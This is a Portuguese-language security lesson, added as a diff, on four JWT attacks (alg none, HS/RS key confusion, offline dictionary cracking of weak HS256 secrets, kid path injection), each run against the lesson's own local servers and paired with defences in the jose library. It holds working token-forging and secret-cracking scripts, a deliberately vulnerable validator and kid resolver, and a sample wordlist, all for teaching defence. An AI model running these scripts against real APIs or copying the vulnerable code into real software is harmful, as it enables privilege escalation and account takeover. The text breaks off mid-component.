@@ -1,0 +1,645 @@
+---
+titulo: "Ataques a JWT"
+resumo: "alg: none, confusão HS/RS, segredo quebrado por dicionário offline e injeção de kid, executados contra servidores de exemplo da própria aula. O que a jose bloqueia sozinha, o que depende das opções e da chave que você passa, e por que a biblioteca certa não basta."
+duracao: "60 min"
+---
+
+import Callout from "../../../../../components/Callout.astro";
+import NaReuniao from "../../../../../components/NaReuniao.astro";
+import Quiz from "../../../../../components/Quiz.astro";
+
+## O problema: “a gente usa uma biblioteca de JWT, então está coberto”
+
+Na revisão de segurança de dois serviços antigos, o time responde a mesma coisa para os dois: “o JWT é validado, usamos biblioteca”. O primeiro serviço, na verdade, tem uma função de validação própria, escrita anos atrás “para não depender de pacote”: ela lê o `alg` do cabeçalho e confere a assinatura do jeito que o token pede. O segundo usa a `jose` com todas as opções certas, e o segredo HS256 é uma frase que alguém copiou de um tutorial e nunca trocou.
+
+Os dois aceitam um token de admin montado por qualquer usuário comum. No primeiro, o defeito é o código. No segundo, a biblioteca fez tudo certo, e o problema era a chave. Esta aula executa os quatro ataques clássicos contra servidores de exemplo, para você separar com precisão o que a biblioteca já bloqueia e o que continua sendo responsabilidade sua.
+
+<Callout tipo="nunca">
+Os ataques desta aula rodam contra servidores que você mesmo sobe, na sua máquina. Executá-los contra uma API de terceiros, ou da sua empresa sem a autorização formal de um teste de intrusão, pode ser crime: no Brasil, a Lei 12.737/2012 tipifica a invasão de dispositivo informático.
+</Callout>
+
+## O conceito: quem escolhe como o token é conferido?
+
+Os quatro ataques têm a mesma raiz: a API deixa **o token**, escrito por quem o montou, decidir alguma coisa sobre a própria verificação. A RFC 8725 (*JSON Web Token Best Current Practices*, BCP 225) descreve cada um deles na seção 2 e a defesa na seção 3.
+
+Eles ficaram famosos em 2015, quando Tim McLean publicou, no blog da Auth0, vulnerabilidades críticas em várias bibliotecas de JWT. O `jsonwebtoken` do Node estava entre elas e foi corrigido na versão 4.2.2 (CVE-2015-9235). Em 2022, o mesmo pacote ainda corrigiu, na 9.0.0, dois casos parecidos: o `none` usado por padrão quando a chave era vazia e nenhum algoritmo era informado (CVE-2022-23540), e a confusão RSA → HMAC por meio de uma função de busca de chave mal escrita (CVE-2022-23541).
+
+### 1. `alg: none`
+
+A RFC 7518 (seção 3.6) define o algoritmo `none`: um JWS **sem proteção**, com a assinatura vazia. Ele existe para casos em que o conteúdo já está protegido por outro meio, e a própria RFC diz que as implementações **não devem** aceitá-lo por padrão. O ataque é trivial: pegar um token, trocar a carga, escrever `"alg": "none"` no cabeçalho e apagar a assinatura (o token termina com o ponto). Um validador que obedece ao `alg` do token não tem o que conferir e aceita.
+
+### 2. Confusão HS/RS
+
+A API valida RS256 com a chave **pública**, e a pública é pública: está no JWKS ou num endpoint qualquer. Um validador que escolhe o algoritmo pelo cabeçalho recebe um token com `"alg": "HS256"` e faz o que o HS256 manda: calcula um HMAC usando “a chave” como segredo. A chave que ele tem na mão é a pública, em PEM. O atacante, que também tem a pública, calcula o mesmo HMAC e assina o que quiser (RFC 8725, seção 2.1).
+
+A defesa é dupla: a API fixa o algoritmo, e a chave tem um **tipo** que só serve para um algoritmo. Uma chave pública RSA não pode virar segredo de HMAC.
+
+### 3. Segredo fraco, quebrado offline
+
+Com HS256, quem tem **um** token válido tem tudo o que precisa para testar segredos candidatos: recalcula o HMAC do cabeçalho e da carga com cada candidato e compara com a assinatura. Não há requisição à API, então não há limite de tentativas, bloqueio de conta nem log (RFC 8725, seção 2.2). Um segredo que é uma palavra, uma frase de tutorial ou uma senha conhecida cai num **ataque de dicionário**; ferramentas como o `hashcat` (modo 16500) fazem isso em GPU. A regra da RFC 8725 (seção 3.5) é direta: senha memorizável **não pode** ser chave de HMAC. A da RFC 7518 (seção 3.2) é o tamanho: 256 bits ou mais para HS256.
+
+Aqui a biblioteca não ajuda: a assinatura forjada com o segredo descoberto é **idêntica** a uma assinatura legítima.
+
+### 4. Injeção pelo `kid`
+
+O `kid` diz qual chave usar, e é escrito pelo atacante. Se o código transforma o `kid` em algo **executável** (um caminho de arquivo, uma consulta SQL, um filtro LDAP), o atacante escolhe a chave:
+
+- `kid` como caminho: `"../publico/estilo.css"` faz a API usar como segredo um arquivo cujo conteúdo qualquer um conhece. O exemplo clássico, em Linux, é `/dev/null`, um segredo vazio; a `jose` recusa chave HMAC vazia (`Zero-length key is not supported`), mas qualquer arquivo de conteúdo conhecido serve, como o exemplo vai mostrar.
+- `kid` numa consulta: `' UNION SELECT 'abc` faz o banco devolver o texto que o atacante escolheu como chave.
+
+A RFC 8725 (seção 3.10, “não confie nas claims recebidas”) manda tratar o `kid` como entrada não confiável. No mesmo grupo estão os cabeçalhos `jku` e `x5u` (URL de onde buscar a chave: seguir cegamente é um SSRF e uma chave escolhida pelo atacante) e `jwk` (a própria chave embutida no token). A regra para os quatro é a mesma do médio: o `kid` só **escolhe entre chaves em que você já confia**.
+
+### O que a `jose` bloqueia e o que depende de você
+
+Comportamento da `jose` 6.2.18. As quatro primeiras linhas são executadas nesta aula; a última foi conferida no código da biblioteca:
+
+| Ataque | A `jose` bloqueia sozinha? | O que depende de você |
+|---|---|---|
+| `alg: none` | **Sim, sempre.** O `jwtVerify` recusa `none` com `ERR_JOSE_NOT_SUPPORTED`, mesmo se você puser `"none"` em `algorithms` | Não validar à mão nem com outra biblioteca que aceite `none` |
+| Confusão HS/RS | **Sim**, pelo tipo da chave: uma chave pública não serve para HMAC | Passar `algorithms` mesmo assim; nunca passar o PEM da pública como `Uint8Array` de segredo |
+| Segredo fraco | **Não.** Ela não confere o tamanho nem a qualidade do segredo HMAC | 32 bytes de `randomBytes`, conferidos na inicialização, guardados num cofre |
+| `kid` injetado | **Não**, quando você passa uma função que resolve a chave: a função é sua | Procurar o `kid` numa lista de chaves já carregadas |
+| `jku` / `x5u` / `jwk` | A `jose` não busca chave pelo `jku` nem pelo `x5u`; o `jwk` embutido só é usado se você passar `EmbeddedJWK` como chave | Não implementar essa busca por conta própria |
+
+E, como na aula [Validar JWT na API](../../medio/validar-jwt/), `iss`, `aud` e a exigência de `exp` também são opções que só valem se você as passar.
+
+## A analogia: o cofre que pergunta ao ladrão qual é a combinação
+
+Imagine um cofre com duas fechaduras, uma de chave e outra de senha, e um aviso no painel: “informe qual fechadura deseja usar”. O ladrão escolhe a de senha e, como a senha de fábrica está no manual, abre. Esse é o validador que obedece ao `alg`: a escolha do método de conferência é do visitante. Escolher “nenhuma fechadura” é o `alg: none`.
+
+O cofre bem feito tem uma fechadura só, decidida por quem o instalou (`algorithms`). Mas nem ele resiste a uma senha `1234`: o segredo fraco não depende da fechadura, e sim da combinação. E o `kid` injetado é o cofre que pergunta ao visitante **em qual gaveta** está a chave reserva, e pega a que estiver lá.
+
+## O diagrama: quem decide cada passo
+
+```text
+ token: {"alg":"HS256","kid":"../publico/estilo.css"} . {carga} . assinatura
+                │                       │
+                ▼                       ▼
+     ┌───────────────────────┐  ┌──────────────────────────────┐
+     │ qual algoritmo?       │  │ qual chave?                  │
+     │ ERRADO: o do cabeçalho│  │ ERRADO: arquivo/consulta     │
+     │ (none, HS com a       │  │ montado com o kid            │
+     │  pública como segredo)│  │                              │
+     │ CERTO: algorithms da  │  │ CERTO: kid procurado numa    │
+     │ API + tipo da chave   │  │ lista de chaves carregadas   │
+     └───────────┬───────────┘  └──────────────┬───────────────┘
+                 └──────────────┬──────────────┘
+                                ▼
+                    assinatura confere?
+                    (com segredo fraco, a do atacante confere,
+                     porque ele descobriu o segredo offline)
+```
+
+## Na prática: os quatro ataques, executados
+
+A pasta de estudo é a mesma do médio, com `"type": "module"`, `jose@6.2.18` e `jsonwebtoken@9.0.3` (instalados com `--save-exact`).
+
+### 1. Um validador artesanal que obedece ao `alg`
+
+`jwt-artesanal.ts` reproduz o erro das bibliotecas de 2015. **Não use este código**; ele existe para ser atacado:
+
+```ts
+import { createHmac, createVerify, timingSafeEqual } from "node:crypto";
+
+// NÃO USE. Validação feita à mão que deixa o "alg" do próprio token escolher como conferir.
+// É o erro das bibliotecas de JWT de 2015, reproduzido aqui para estudo.
+export function verificarArtesanal(token: string, chave: string): Record<string, unknown> {
+  const [h = "", c = "", assinatura = ""] = token.split(".");
+  const cabecalho = JSON.parse(Buffer.from(h, "base64url").toString("utf8"));
+  const conteudo = `${h}.${c}`;
+
+  let ok = false;
+  if (cabecalho.alg === "none") {
+    ok = true; // token sem assinatura: nada a conferir
+  } else if (cabecalho.alg === "HS256") {
+    const esperada = createHmac("sha256", chave).update(conteudo).digest();
+    const recebida = Buffer.from(assinatura, "base64url");
+    ok = recebida.length === esperada.length && timingSafeEqual(recebida, esperada);
+  } else if (cabecalho.alg === "RS256") {
+    ok = createVerify("RSA-SHA256").update(conteudo).verify(chave, assinatura, "base64url");
+  }
+  if (!ok) throw new Error(`assinatura inválida (alg ${cabecalho.alg})`);
+
+  const carga = JSON.parse(Buffer.from(c, "base64url").toString("utf8"));
+  if (typeof carga.exp !== "number" || carga.exp < Date.now() / 1000) throw new Error("token expirado");
+  return carga;
+}
+```
+
+`api-artesanal.ts` emite tokens RS256 (o login, sem senha, para o exemplo caber na tela) e protege `/api/admin/relatorio`. A pública fica em `/chave-publica.pem`, como ficaria num JWKS. A variável `VALIDADOR=jose` troca a validação artesanal pela `jose`, com o algoritmo fixo:
+
+```ts
+import { createServer } from "node:http";
+import type { ServerResponse } from "node:http";
+import { createPrivateKey, createPublicKey, generateKeyPairSync } from "node:crypto";
+import { SignJWT, jwtVerify } from "jose";
+import { verificarArtesanal } from "./jwt-artesanal.ts";
+
+// Par RS256 gerado na inicialização, só para o estudo. A pública é pública de verdade:
+// a API a serve em /chave-publica.pem, como faria um JWKS.
+const par = generateKeyPairSync("rsa", { modulusLength: 2048 });
+const PRIVADA = createPrivateKey(par.privateKey.export({ type: "pkcs8", format: "pem" }));
+const PUBLICA_PEM = par.publicKey.export({ type: "spki", format: "pem" }).toString();
+const PUBLICA = createPublicKey(PUBLICA_PEM);
+
+// VALIDADOR=jose troca a validação feita à mão pela jose, com o algoritmo fixo.
+const VALIDADOR = process.env.VALIDADOR === "jose" ? "jose" : "artesanal";
+
+async function validar(token: string): Promise<Record<string, unknown>> {
+  if (VALIDADOR === "artesanal") return verificarArtesanal(token, PUBLICA_PEM);
+  const { payload } = await jwtVerify(token, PUBLICA, {
+    algorithms: ["RS256"],
+    issuer: "https://auth.exemplo.com",
+    audience: "api-pedidos",
+    requiredClaims: ["exp", "sub"],
+  });
+  return payload;
+}
+
+function json(res: ServerResponse, status: number, corpo: unknown, cabecalhos: Record<string, string> = {}) {
+  res.writeHead(status, { "Content-Type": "application/json", ...cabecalhos });
+  res.end(JSON.stringify(corpo) + "\n");
+}
+
+const servidor = createServer(async (req, res) => {
+  if (req.method === "GET" && req.url === "/chave-publica.pem") {
+    res.writeHead(200, { "Content-Type": "application/x-pem-file" });
+    return res.end(PUBLICA_PEM);
+  }
+
+  if (req.method === "POST" && req.url === "/entrar") {
+    // (sem senha: o foco aqui é a validação; o atacante é um usuário comum, com papel leitor)
+    const token = await new SignJWT({ papel: "leitor" })
+      .setProtectedHeader({ alg: "RS256", typ: "JWT" })
+      .setSubject("u7")
+      .setIssuer("https://auth.exemplo.com")
+      .setAudience("api-pedidos")
+      .setExpirationTime("10m")
+      .sign(PRIVADA);
+    return json(res, 200, { token });
+  }
+
+  if (req.method === "GET" && req.url === "/api/admin/relatorio") {
+    const token = req.headers.authorization?.replace(/^Bearer /i, "") ?? "";
+    let carga: Record<string, unknown>;
+    try {
+      carga = await validar(token);
+    } catch (erro) {
+      const { code, message } = erro as { code?: string; message: string };
+      console.log(`[${VALIDADOR}] 401: ${code ?? "Erro"}: ${message}`);
+      return json(res, 401, { erro: "autenticação necessária" }, { "WWW-Authenticate": 'Bearer realm="api", error="invalid_token"' });
+    }
+    if (carga.papel !== "admin") return json(res, 403, { erro: "permissão insuficiente" });
+    console.log(`[${VALIDADOR}] 200 para ${String(carga.sub)} com papel admin`);
+    return json(res, 200, { relatorio: "faturamento de novembro" });
+  }
+
+  return json(res, 404, { erro: "não encontrado" });
+});
+
+servidor.listen(3000, "127.0.0.1", () => console.log(`API em http://127.0.0.1:3000 (validador: ${VALIDADOR})`));
+```
+
+O atacante é um usuário comum, com papel `leitor`. `forjar.ts` pega o token legítimo dele, troca o papel para `admin` e o reassina do jeito pedido:
+
+```ts
+import { createHmac } from "node:crypto";
+import { readFileSync } from "node:fs";
+
+// Uso: node forjar.ts <modo> <token legítimo> [chave]
+//   none                 cabeçalho alg "none" e assinatura vazia
+//   hs256 <arquivo>      HMAC-SHA256 com o conteúdo do arquivo como segredo
+// Pega um token legítimo de usuário comum e devolve o mesmo token com papel admin.
+const [modo, token = "", arquivo = ""] = process.argv.slice(2);
+const b64 = (o: unknown) => Buffer.from(JSON.stringify(o)).toString("base64url");
+
+const carga = JSON.parse(Buffer.from(token.split(".")[1] ?? "", "base64url").toString("utf8"));
+carga.papel = "admin";
+
+if (modo === "none") {
+  console.log(`${b64({ alg: "none", typ: "JWT" })}.${b64(carga)}.`);
+} else if (modo === "hs256") {
+  const chave = readFileSync(arquivo);
+  const conteudo = `${b64({ alg: "HS256", typ: "JWT" })}.${b64(carga)}`;
+  console.log(`${conteudo}.${createHmac("sha256", chave).update(conteudo).digest("base64url")}`);
+} else {
+  console.error("modo desconhecido: use none ou hs256");
+  process.exit(1);
+}
+```
+
+`ataque-artesanal.sh`:
+
+```bash
+admin() { curl -s -o /dev/null -w '%{http_code}\n' -H "Authorization: Bearer $1" http://127.0.0.1:3000/api/admin/relatorio; }
+
+TOKEN=$(curl -s -X POST http://127.0.0.1:3000/entrar | node -pe 'JSON.parse(require("fs").readFileSync(0)).token')
+echo "token legítimo (leitor):      $(admin "$TOKEN")"
+
+NONE=$(node forjar.ts none "$TOKEN")
+echo "alg none, papel admin:        $(admin "$NONE")"
+
+curl -s http://127.0.0.1:3000/chave-publica.pem -o publica-baixada.pem
+HSRS=$(node forjar.ts hs256 "$TOKEN" publica-baixada.pem)
+echo "HS256 com a chave pública:    $(admin "$HSRS")"
+```
+
+Suba a API com `node api-artesanal.ts` e, em outro terminal, rode `sh ataque-artesanal.sh`:
+
+```text
+token legítimo (leitor):      403
+alg none, papel admin:        200
+HS256 com a chave pública:    200
+```
+
+```text
+API em http://127.0.0.1:3000 (validador: artesanal)
+[artesanal] 200 para u7 com papel admin
+[artesanal] 200 para u7 com papel admin
+```
+
+Os dois tokens forjados entraram como admin. O primeiro não tem assinatura nenhuma. O segundo foi assinado com um arquivo que a própria API publica. Nenhum dos dois exigiu roubar nada.
+
+Agora com a `jose`: pare a API, suba de novo com `VALIDADOR=jose node api-artesanal.ts` e rode o mesmo script:
+
+```text
+token legítimo (leitor):      403
+alg none, papel admin:        401
+HS256 com a chave pública:    401
+```
+
+```text
+API em http://127.0.0.1:3000 (validador: jose)
+[jose] 401: ERR_JOSE_ALG_NOT_ALLOWED: "alg" (Algorithm) Header Parameter value not allowed
+[jose] 401: ERR_JOSE_ALG_NOT_ALLOWED: "alg" (Algorithm) Header Parameter value not allowed
+```
+
+Com `algorithms: ["RS256"]`, os dois tokens nem chegam ao cálculo da assinatura: o `alg` deles não está na lista.
+
+### 2. E sem a lista de algoritmos?
+
+O erro de configuração mais comum é esquecer o `algorithms`. `bibliotecas.ts` monta os dois tokens forjados e os valida sem a lista, na `jose` e no `jsonwebtoken` (rode depois do ataque, que baixou o `publica-baixada.pem`):
+
+```ts
+import { createHmac, createPublicKey } from "node:crypto";
+import { readFileSync } from "node:fs";
+import { jwtVerify } from "jose";
+import type { JWTVerifyOptions } from "jose";
+import jwt from "jsonwebtoken";
+
+// Os dois tokens forjados, validados SEM a lista de algoritmos (o erro de configuração mais comum).
+const pem = readFileSync("publica-baixada.pem");
+const b64 = (o: unknown) => Buffer.from(JSON.stringify(o)).toString("base64url");
+const carga = b64({ sub: "u7", papel: "admin", exp: Math.floor(Date.now() / 1000) + 600 });
+const none = `${b64({ alg: "none", typ: "JWT" })}.${carga}.`;
+const conteudo = `${b64({ alg: "HS256", typ: "JWT" })}.${carga}`;
+const hsComPublica = `${conteudo}.${createHmac("sha256", pem).update(conteudo).digest("base64url")}`;
+
+const casos: [string, string, JWTVerifyOptions | undefined][] = [
+  ["none, sem algorithms", none, undefined],
+  ['none, algorithms ["none"]', none, { algorithms: ["none"] }],
+  ["HS256 com a pública, sem algorithms", hsComPublica, undefined],
+];
+
+const publica = createPublicKey(pem);
+for (const [nome, token, opcoes] of casos) {
+  try {
+    await jwtVerify(token, publica, opcoes);
+    console.log(`jose         | ${nome}: ACEITO`);
+  } catch (erro) {
+    const { code, name, message } = erro as { code?: string; name: string; message: string };
+    console.log(`jose         | ${nome}: ${code ?? name}: ${message}`);
+  }
+}
+
+// jsonwebtoken 9.0.3, com a pública em PEM, também sem a opção algorithms.
+for (const [nome, token] of [["none, sem algorithms", none], ["HS256 com a pública, sem algorithms", hsComPublica]]) {
+  try {
+    jwt.verify(token, pem);
+    console.log(`jsonwebtoken | ${nome}: ACEITO`);
+  } catch (erro) {
+    console.log(`jsonwebtoken | ${nome}: ${(erro as Error).message}`);
+  }
+}
+
+// Na jsonwebtoken, o none ainda existe, mas só quando pedido explicitamente e sem chave.
+const aceito = jwt.verify(none, "", { algorithms: ["none"] }) as { papel: string };
+console.log(`jsonwebtoken | none, algorithms ["none"] e chave vazia: ACEITO, papel ${aceito.papel}`);
+```
+
+```bash
+node bibliotecas.ts
+```
+
+```text
+jose         | none, sem algorithms: ERR_JOSE_NOT_SUPPORTED: alg none is not supported either by JOSE or your javascript runtime
+jose         | none, algorithms ["none"]: ERR_JOSE_NOT_SUPPORTED: alg none is not supported either by JOSE or your javascript runtime
+jose         | HS256 com a pública, sem algorithms: TypeError: KeyObject instances must be of type "secret" for the HS256 algorithm
+jsonwebtoken | none, sem algorithms: jwt signature is required
+jsonwebtoken | HS256 com a pública, sem algorithms: invalid algorithm
+jsonwebtoken | none, algorithms ["none"] e chave vazia: ACEITO, papel admin
+```
+
+Leia as linhas:
+
+- A `jose` **não implementa** o `none` no `jwtVerify`: nem pedindo ela aceita. É a parte em que a biblioteca certa já protege você.
+- A confusão HS/RS cai na `jose` mesmo sem `algorithms`, porque a chave passada é um `KeyObject` público, e o HS256 exige uma chave do tipo `secret`. Se o código passasse o **texto** do PEM como segredo (`new TextEncoder().encode(pem)`), a chave seria um segredo comum e o ataque voltaria. Fixar `algorithms` fecha também esse caso.
+- No `jsonwebtoken` 9.0.3, a pública em PEM restringe os algoritmos aceitos aos assimétricos, e o HS256 é recusado. O `none` só passa quando alguém **pede**: `algorithms: ["none"]` com a chave vazia. Uma lista de algoritmos montada a partir de configuração, com `none` dentro, reabre o ataque inteiro.
+
+### 3. O segredo fraco, com a `jose` bem configurada
+
+`api-segredo-fraco.ts` valida como manda o médio, com algoritmo fixo, `iss`, `aud` e `exp` obrigatório. Só falta a checagem de tamanho do segredo, de propósito:
+
+```ts
+import { createServer } from "node:http";
+import type { ServerResponse } from "node:http";
+import { SignJWT, jwtVerify } from "jose";
+
+// Validação correta com a jose: algoritmo fixo, iss, aud, exp obrigatório.
+// O que falta, de propósito: a checagem de tamanho do segredo da aula "Validar JWT na API".
+const SEGREDO = new TextEncoder().encode(process.env.SEGREDO_ESTUDO ?? "");
+const OPCOES = {
+  algorithms: ["HS256"],
+  issuer: "https://auth.exemplo.com",
+  audience: "api-pedidos",
+  requiredClaims: ["exp", "sub"],
+  clockTolerance: 5,
+};
+
+function json(res: ServerResponse, status: number, corpo: unknown) {
+  const cabecalhos: Record<string, string> = { "Content-Type": "application/json" };
+  if (status === 401) cabecalhos["WWW-Authenticate"] = 'Bearer realm="api", error="invalid_token"';
+  res.writeHead(status, cabecalhos);
+  res.end(JSON.stringify(corpo) + "\n");
+}
+
+const servidor = createServer(async (req, res) => {
+  if (req.method === "POST" && req.url === "/entrar") {
+    const token = await new SignJWT({ papel: "leitor" })
+      .setProtectedHeader({ alg: "HS256", typ: "JWT" })
+      .setSubject("u7")
+      .setIssuer(OPCOES.issuer)
+      .setAudience(OPCOES.audience)
+      .setExpirationTime("10m")
+      .sign(SEGREDO);
+    return json(res, 200, { token });
+  }
+
+  if (req.method === "GET" && req.url === "/api/admin/relatorio") {
+    try {
+      const { payload } = await jwtVerify(req.headers.authorization?.replace(/^Bearer /i, "") ?? "", SEGREDO, OPCOES);
+      if (payload.papel !== "admin") return json(res, 403, { erro: "permissão insuficiente" });
+      console.log(`200 para ${String(payload.sub)} com papel admin`);
+      return json(res, 200, { relatorio: "faturamento de novembro" });
+    } catch (erro) {
+      console.log(`401: ${(erro as { code?: string }).code}`);
+      return json(res, 401, { erro: "autenticação necessária" });
+    }
+  }
+
+  return json(res, 404, { erro: "não encontrado" });
+});
+
+servidor.listen(3000, "127.0.0.1", () => console.log("API em http://127.0.0.1:3000"));
+```
+
+A lista de palavras da aula, `palavras.txt`, tem 16 linhas no estilo do que se encontra em repositórios e tutoriais (uma lista real de ataque tem milhões):
+
+```text
+123456
+senha
+admin
+segredo
+secret
+jwt-secret
+changeme
+minha-api
+api-pedidos
+pedidos2026
+trocar-em-producao
+chave-da-api
+desenvolvimento
+teste123
+mudar-depois
+segredo-do-jwt
+```
+
+`quebrar.ts` é o ataque de dicionário. Ele recebe um token e a lista e não faz requisição nenhuma:
+
+```ts
+import { createHmac, timingSafeEqual } from "node:crypto";
+import { readFileSync } from "node:fs";
+
+// Uso: node quebrar.ts <token HS256> <lista de palavras>
+// Ataque de dicionário OFFLINE: nenhuma requisição à API, só HMAC e comparação.
+const [token = "", lista = ""] = process.argv.slice(2);
+const [cabecalho, carga, assinatura = ""] = token.split(".");
+const alvo = Buffer.from(assinatura, "base64url");
+const conteudo = `${cabecalho}.${carga}`;
+
+const inicio = performance.now();
+let tentativas = 0;
+for (const palavra of readFileSync(lista, "utf8").split(/\r?\n/).filter(Boolean)) {
+  tentativas++;
+  const calculada = createHmac("sha256", palavra).update(conteudo).digest();
+  if (timingSafeEqual(calculada, alvo)) {
+    console.error(`segredo encontrado em ${tentativas} tentativas, ${(performance.now() - inicio).toFixed(1)} ms`);
+    console.log(palavra); // só a palavra vai para a saída padrão, para o script usar
+    process.exit(0);
+  }
+}
+console.error(`nenhuma palavra da lista serviu (${tentativas} tentativas)`);
+process.exit(1);
+```
+
+`ataque-segredo.sh` faz login como usuário comum, quebra o segredo, forja o token de admin com o `forjar.ts` da seção 1 e chama a API:
+
+```bash
+admin() { curl -s -o /dev/null -w '%{http_code}\n' -H "Authorization: Bearer $1" http://127.0.0.1:3000/api/admin/relatorio; }
+
+TOKEN=$(curl -s -X POST http://127.0.0.1:3000/entrar | node -pe 'JSON.parse(require("fs").readFileSync(0)).token')
+echo "token legítimo (leitor): $(admin "$TOKEN")"
+
+SEGREDO=$(node quebrar.ts "$TOKEN" palavras.txt) || exit 1
+printf '%s' "$SEGREDO" > segredo-descoberto.txt
+FORJADO=$(node forjar.ts hs256 "$TOKEN" segredo-descoberto.txt)
+echo "forjado com o segredo \"$SEGREDO\", papel admin: $(admin "$FORJADO")"
+```
+
+Com um segredo de dicionário (`SEGREDO_ESTUDO=mudar-depois node api-segredo-fraco.ts`):
+
+```text
+token legítimo (leitor): 403
+segredo encontrado em 15 tentativas, 1.7 ms
+forjado com o segredo "mudar-depois", papel admin: 200
+```
+
+```text
+API em http://127.0.0.1:3000
+200 para u7 com papel admin
+```
+
+E com 32 bytes aleatórios:
+
+```bash
+SEGREDO_ESTUDO=$(node -e "console.log(require('node:crypto').randomBytes(32).toString('base64url'))") node api-segredo-fraco.ts
+```
+
+```text
+token legítimo (leitor): 403
+nenhuma palavra da lista serviu (16 tentativas)
+```
+
+Repare no log do primeiro caso: a API registrou um `200` normal. O token forjado tem `iss`, `aud` e `exp` corretos (o atacante copiou tudo do token legítimo) e uma assinatura válida. Para a API, é um token emitido por ela.
+
+E uma lista maior não resolveria o segundo caso? `velocidade.ts` mede quantos candidatos um núcleo, em Node, testa por segundo, e o que isso significa para alguns tamanhos de segredo:
+
+```ts
+import { createHmac } from "node:crypto";
+
+// Quantos segredos candidatos um único núcleo, em Node, testa por segundo?
+const conteudo = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ1NyIsInBhcGVsIjoibGVpdG9yIn0";
+const n = 1_000_000;
+const inicio = performance.now();
+for (let i = 0; i < n; i++) createHmac("sha256", `candidato-${i}`).update(conteudo).digest();
+const porSegundo = n / ((performance.now() - inicio) / 1000);
+console.log(`${Math.round(porSegundo).toLocaleString("pt-BR")} tentativas por segundo`);
+
+const dias = (espaco: number) => espaco / porSegundo / 86400;
+console.log(`8 letras minúsculas (26^8): ${dias(26 ** 8).toFixed(1)} dias`);
+console.log(`8 caracteres de letras e dígitos (62^8): ${(dias(62 ** 8) / 365).toFixed(0)} anos`);
+console.log(`32 bytes aleatórios (2^256): ${(dias(2 ** 256) / 365).toExponential(1)} anos`);
+```
+
+```text
+245.437 tentativas por segundo
+8 letras minúsculas (26^8): 9.8 dias
+8 caracteres de letras e dígitos (62^8): 28 anos
+32 bytes aleatórios (2^256): 1.5e+64 anos
+```
+
+Os números são de um núcleo de CPU, rodando JavaScript. Um atacante divide o trabalho entre todos os núcleos e GPUs que tiver, com ferramentas feitas para isso, e os prazos das duas primeiras linhas encolhem na mesma proporção. A terceira continua fora do alcance de qualquer hardware: é por isso que a regra é **bytes aleatórios**, e não “uma senha comprida”.
+
+### 4. `kid` como caminho de arquivo
+
+Aqui a `jose` faz tudo certo, e o problema mora na função que você entrega a ela. Prepare uma pasta de chaves e um arquivo público, como uma API que serve estáticos (`preparar-kid.sh`):
+
+```bash
+mkdir -p chaves publico
+node -e "require('fs').writeFileSync('chaves/k1', require('node:crypto').randomBytes(32))"
+printf 'body { font-family: sans-serif; }\n' > publico/estilo.css
+```
+
+`kid.ts` valida o mesmo token forjado com dois resolvedores de chave:
+
+```ts
+import { createHmac } from "node:crypto";
+import { readFile } from "node:fs/promises";
+import { jwtVerify } from "jose";
+import type { JWTHeaderParameters } from "jose";
+
+// A API guarda os segredos HS256 em ./chaves/<kid> e serve arquivos estáticos de ./publico.
+// Dois jeitos de transformar o "kid" do token numa chave:
+
+// 1. NÃO USE: o kid vira caminho de arquivo, sem conferência.
+const chavePeloArquivo = async (cabecalho: JWTHeaderParameters) => readFile(`chaves/${cabecalho.kid}`);
+
+// 2. O kid só escolhe entre chaves que a API já carregou.
+const CHAVES = new Map([["k1", await readFile("chaves/k1")]]);
+const chavePelaLista = async (cabecalho: JWTHeaderParameters) => {
+  const chave = CHAVES.get(cabecalho.kid ?? "");
+  if (!chave) throw new Error(`kid desconhecido: ${cabecalho.kid}`);
+  return chave;
+};
+
+// O atacante sabe o conteúdo de publico/estilo.css: qualquer um baixa esse arquivo.
+const b64 = (o: unknown) => Buffer.from(JSON.stringify(o)).toString("base64url");
+const conhecido = await readFile("publico/estilo.css");
+const conteudo = `${b64({ alg: "HS256", kid: "../publico/estilo.css" })}.${b64({ sub: "u7", papel: "admin", exp: Math.floor(Date.now() / 1000) + 600 })}`;
+const forjado = `${conteudo}.${createHmac("sha256", conhecido).update(conteudo).digest("base64url")}`;
+
+for (const [nome, chave] of [["kid como caminho", chavePeloArquivo], ["kid numa lista", chavePelaLista]] as const) {
+  try {
+    const { payload } = await jwtVerify(forjado, chave, { algorithms: ["HS256"], requiredClaims: ["exp", "sub"] });
+    console.log(`${nome}: ACEITO, papel ${payload.papel}`);
+  } catch (erro) {
+    console.log(`${nome}: recusado (${(erro as Error).message})`);
+  }
+}
+```
+
+```bash
+sh preparar-kid.sh
+node kid.ts
+```
+
+```text
+kid como caminho: ACEITO, papel admin
+kid numa lista: recusado (kid desconhecido: ../publico/estilo.css)
+```
+
+O `algorithms: ["HS256"]` estava lá, e o token passou. O atacante não precisou descobrir o segredo `k1`: ele **escolheu** outro, um arquivo que qualquer um baixa. Com o `Map`, o `kid` deixa de ser um caminho e vira só um nome, procurado entre as chaves que a API carregou na inicialização.
+
+<Callout tipo="atencao">
+O mesmo vale para o `kid` usado numa consulta ao banco (`SELECT chave FROM chaves WHERE kid = '...'`). Consulta parametrizada evita a injeção de SQL, mas a regra mais forte continua sendo a lista: chaves carregadas de uma fonte sua, e o `kid` só escolhe entre elas.
+</Callout>
+
+## Resumo
+
+- Os quatro ataques têm uma raiz: deixar o token decidir algo da própria verificação (o algoritmo ou a chave).
+- **`alg: none`** e **confusão HS/RS** fecham com a lista `algorithms` fixada pela API e chaves com tipo certo. A `jose` recusa `none` sempre e recusa usar uma chave pública como segredo HMAC.
+- **Segredo fraco** é quebrado offline, com um token só e sem tocar a API. A biblioteca não percebe: a assinatura forjada é válida. Só 256 bits aleatórios resolvem.
+- **`kid` injetado**: o `kid` escolhe entre chaves já carregadas; nunca vira caminho, consulta ou URL. `jku`, `x5u` e `jwk` seguem a mesma regra.
+- A biblioteca certa bloqueia uma parte. A outra parte são as opções que você passa (`algorithms`, `issuer`, `audience`, `requiredClaims`), o segredo que você gera e a função de chave que você escreve.
+
+<NaReuniao
+  frases={[
+    "Usar a jose fecha o alg none e a confusão HS/RS, mas não sabe se o nosso segredo é forte: quem tiver um token testa candidatos offline, sem a API ver nada.",
+    "O alg e o kid vêm escritos pelo atacante. A API fixa a lista de algoritmos, e o kid só escolhe entre chaves que a gente já carregou.",
+    "Esse validador próprio deixa o token escolher o algoritmo: dá para entrar como admin com alg none. A correção é trocar pela biblioteca com algorithms fixo, não remendar o if.",
+  ]}
+  mitos={[
